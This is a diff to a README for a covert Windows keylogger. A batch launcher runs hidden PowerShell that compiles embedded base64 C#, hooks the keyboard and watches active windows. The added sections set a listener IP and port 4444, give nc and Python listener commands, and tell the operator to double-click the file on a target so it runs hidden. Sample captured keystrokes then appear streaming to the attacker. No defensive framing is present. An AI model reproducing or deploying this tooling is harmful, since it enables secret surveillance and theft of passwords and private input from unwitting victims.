@@ -47,23 +47,26 @@ The C# assembly installs a `WH_KEYBOARD_LL` hook, translates keypresses via `ToU
 ---
 
 ## Architecture
-launcher.bat ──(VBScript)──► hidden cmd ──► powershell --hidden
-│
-▼
-extract base64 C# from self
-│
-▼
-CSharpCodeProvider.CompileAssemblyFromSource
-│
-▼
-KLog_7f3a.Start()
-│ │
-▼ ▼
-keyboard hook window watcher
-│ │
-└────┬────┘
-▼
-Queue<string> ──► Flusher thread ──► TCP stream
+
+```text
+launcher.bat  ──(VBScript)──►  hidden cmd  ──►  powershell --hidden
+                                                    │
+                                                    ▼
+                                    extract base64 C# from self
+                                                    │
+                                                    ▼
+                                    CSharpCodeProvider.CompileAssemblyFromSource
+                                                    │
+                                                    ▼
+                                    KLog_7f3a.Start()
+                                       │         │
+                                       ▼         ▼
+                              keyboard hook   window watcher
+                                       │         │
+                                       └────┬────┘
+                                            ▼
+                                    Queue<string> ──► Flusher thread ──► TCP stream
+```
 
 ---
 
@@ -84,13 +87,19 @@ Before deploying, edit the following in the PowerShell block:
 ```powershell
 $ip   = 'Target_IP'   # ← change to your listener IP
 $port = 4444          # ← change to your listener port
----
-## Usage
+```
 
 The C# is embedded as a **base64 blob** (`$b64`). To modify the C# source, re-encode it:
 
 ```powershell
 [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes((Get-Content .\KLog.cs -Raw)))
+```
+
+Paste the result into the `$b64` here-string.
+
+---
+
+## Usage
 
 ### 1. Start your listener
 
@@ -100,6 +109,28 @@ nc -lvnp 4444
 
 # or use a Python listener
 python3 -c "import socket;s=socket.socket();s.bind(('0.0.0.0',4444));s.listen(1);c,_=s.accept();[print(c.recv(4096).decode(errors='replace'),end='') for _ in iter(int,1)]"
+```
+
+### 2. Update `Target_IP` / `port` in the script
+
+Open the `.bat` and edit the two variables noted above.
+
+### 3. Execute on the target
+
+Double-click the `.bat`. The console window closes after ~1 second and the payload runs hidden.
+
+### 4. Observe output
+
+Keystrokes stream to your listener in near-real-time, e.g.:
+
+```text
+[WINDOW] Untitled - Notepad
+hello world[Enter]
+[WINDOW] Command Prompt
+[Ctrl+c]
+```
+
+---
 
 ## Limitations
 
